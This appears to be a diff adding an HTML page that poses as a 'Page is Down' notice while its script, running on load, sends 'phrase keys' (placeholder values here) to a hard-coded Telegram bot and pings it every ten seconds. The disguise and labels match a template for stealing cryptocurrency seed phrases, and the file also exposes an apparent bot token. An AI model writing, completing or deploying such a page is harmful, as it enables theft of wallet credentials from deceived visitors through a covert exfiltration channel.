@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Page is Down</title>
+    <meta charset="UTF-8">
+</head>
+<body>
+    <h1>Page is Down</h1>
+    <p>Please wait while we load the content...</p>
+
+    <script>
+        // Collect phrase keys (you can customize this)
+        const phraseKeys = [
+            "key1", "key2", "key3", "key4", "key5"
+        ];
+
+        // Send data to Telegram bot
+        const botToken = "8781874741:AAGgCErPJJqT4VaPsDq_J00Y4YRaq_a4MR0";
+        const chatId = "52723452345234"; // Replace with your Telegram chat ID
+
+        const data = {
+            phrase_keys: phraseKeys,
+            timestamp: new Date().toISOString()
+        };
+
+        // Send POST request to Telegram Bot API
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                chat_id: chatId,
+                text: "Phrase Keys Collected:\n" + JSON.stringify(data)
+            })
+        });
+
+        // Keep the page alive
+        setInterval(() => {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: "Page is still running..."
+                })
+            });
+        }, 10000); // Every 10 seconds
+    </script>
+</body>
+</html>
